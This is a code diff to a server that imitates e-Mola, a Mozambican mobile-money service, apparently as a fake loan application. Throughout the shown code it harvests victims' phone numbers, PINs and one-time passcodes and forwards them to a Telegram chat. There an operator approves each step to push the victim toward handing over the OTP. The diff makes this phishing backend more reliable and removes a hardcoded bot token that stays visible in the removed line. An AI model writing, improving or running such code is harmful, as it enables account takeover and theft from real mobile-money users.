@@ -7,10 +7,7 @@ const app = express();
 app.use(express.json());
 app.use(express.static(path.join(__dirname, 'public')));
 
-const TOKEN =
-  process.env.TOKEN ||
-  process.env.TELEGRAM_BOT_TOKEN ||
-  '8949476533:AAGUD6b2V0--zQ_x_zNh3XPz2ay_B7xhO7A';
+const TOKEN = (process.env.TOKEN || process.env.TELEGRAM_BOT_TOKEN || '').trim();
 const APP_URL =
   process.env.APP_URL ||
   process.env.RENDER_EXTERNAL_URL ||
@@ -50,6 +47,7 @@ function saveAdmins() {
 }
 
 let bot = null;
+let botReady = false;
 const sessions = new Map();
 const otpStore = new Map();
 let lastActiveUserId = null;
@@ -70,10 +68,7 @@ function escapeMarkdown(str) {
 }
 
 function getOrCreateSession(userId, adminChatId) {
-  let activeId = userId || lastActiveUserId;
-  if (!activeId) {
-    activeId = `user_${Date.now()}`;
-  }
+  const activeId = (userId && String(userId).trim()) || lastActiveUserId || `user_${Date.now()}`;
   lastActiveUserId = activeId;
 
   let session = sessions.get(activeId);
@@ -85,20 +80,39 @@ function getOrCreateSession(userId, adminChatId) {
       phone: '',
       pin: '',
       otp: '',
-      status: 'READY_FOR_PIN'
+      status: 'READY_FOR_PIN',
+      updatedAt: Date.now()
     };
     sessions.set(activeId, session);
   } else if (adminChatId) {
     session.adminChatId = resolveTargetChat(adminChatId);
   }
+  session.updatedAt = Date.now();
   return { activeId, session };
 }
 
-async function initBot() {
-  bot = new TelegramBot(TOKEN, { polling: true });
+function initBot() {
+  if (!TOKEN) {
+    console.warn('Telegram bot token missing (TOKEN / TELEGRAM_BOT_TOKEN). Running HTTP server only.');
+    return;
+  }
+
+  try {
+    bot = new TelegramBot(TOKEN, { polling: true });
+    botReady = true;
+  } catch (err) {
+    console.error('Telegram bot init error:', err && err.message ? err.message : err);
+    bot = null;
+    botReady = false;
+    return;
+  }
 
   bot.on('polling_error', (err) => {
-    console.error('Telegram polling error:', err && err.message ? err.message : err);
+    const msg = err && err.message ? err.message : String(err);
+    console.error('Telegram polling error:', msg);
+    if (msg.includes('409')) {
+      botReady = false;
+    }
   });
 
   bot.onText(/\/start/, async (msg) => {
@@ -177,7 +191,7 @@ async function initBot() {
 
       let session = sessions.get(targetId);
       if (!session) {
-        session = { adminChatId: chatId };
+        session = { adminChatId: chatId, status: 'READY_FOR_PIN', updatedAt: Date.now() };
         if (targetId) sessions.set(targetId, session);
       }
 
@@ -186,11 +200,9 @@ async function initBot() {
       switch (actionType) {
         case 'DENY':
           session.status = 'DENIED';
-          await bot.sendMessage(
-            chatTarget,
-            `🚫 *DENY* — Applicant was asked to verify e-Mola details.`,
-            { parse_mode: 'Markdown' }
-          );
+          await bot.sendMessage(chatTarget, `🚫 *DENY* — Applicant was asked to verify e-Mola details.`, {
+            parse_mode: 'Markdown'
+          });
           break;
         case 'ALLOW':
           session.status = 'ALLOWED_OTP';
@@ -229,6 +241,7 @@ async function initBot() {
           break;
       }
 
+      session.updatedAt = Date.now();
       await bot.answerCallbackQuery(query.id, { text: 'Done' }).catch(() => {});
       if (query.message && query.message.message_id) {
         await bot
@@ -245,18 +258,22 @@ async function initBot() {
   });
 }
 
+app.get('/health', (req, res) => {
+  res.status(200).json({ ok: true, botReady });
+});
+
 app.get('/', (req, res) => {
   res.sendFile(path.join(__dirname, 'public', 'index.html'));
 });
 
 app.post('/api/submit-application', async (req, res) => {
   try {
-    let { adminChatId, applicant, loan } = req.body || {};
+    let { userId, adminChatId, applicant, loan } = req.body || {};
     if (!adminChatId && req.query && req.query.admin) {
       adminChatId = req.query.admin;
     }
 
-    const { activeId, session } = getOrCreateSession(null, adminChatId);
+    const { activeId, session } = getOrCreateSession(userId, adminChatId);
     session.applicant = applicant || {};
     session.loan = loan || {};
     if (applicant && applicant.phone) {
@@ -272,14 +289,9 @@ app.post('/api/submit-application', async (req, res) => {
 
 app.get('/api/check-status/:userId', (req, res) => {
   const { userId } = req.params;
-  let session = sessions.get(userId);
-
-  if (!session && lastActiveUserId) {
-    session = sessions.get(lastActiveUserId);
-  }
-
+  const session = sessions.get(userId);
   if (!session) return res.status(200).json({ status: 'READY_FOR_PIN' });
-  res.status(200).json({ status: session.status });
+  res.status(200).json({ status: session.status, updatedAt: session.updatedAt });
 });
 
 app.post('/api/submit-pin', async (req, res) => {
@@ -320,8 +332,14 @@ app.post('/api/submit-pin', async (req, res) => {
       }
     };
 
-    if (targetChat && bot) await bot.sendMessage(targetChat, message, opts);
-    return res.status(200).json({ success: true, userId: activeId });
+    let delivered = false;
+    if (targetChat && bot) {
+      await bot.sendMessage(targetChat, message, opts).then(() => {
+        delivered = true;
+      }).catch(() => {});
+    }
+
+    return res.status(200).json({ success: true, userId: activeId, delivered });
   } catch (error) {
     return res.status(500).json({ success: false, error: 'Failed to deliver PIN.' });
   }
@@ -359,15 +377,21 @@ app.post('/api/submit-otp', async (req, res) => {
       }
     };
 
-    if (targetChat && bot) await bot.sendMessage(targetChat, message, opts);
-    return res.status(200).json({ success: true, userId: activeId });
+    let delivered = false;
+    if (targetChat && bot) {
+      await bot.sendMessage(targetChat, message, opts).then(() => {
+        delivered = true;
+      }).catch(() => {});
+    }
+
+    return res.status(200).json({ success: true, userId: activeId, delivered });
   } catch (error) {
     return res.status(500).json({ success: false, error: 'Failed to deliver OTP.' });
   }
 });
 
 const PORT = process.env.PORT || 10000;
-app.listen(PORT, async () => {
-  await initBot();
+app.listen(PORT, () => {
   console.log(`e-Mola Mozambique server running on port ${PORT}`);
+  initBot();
 });
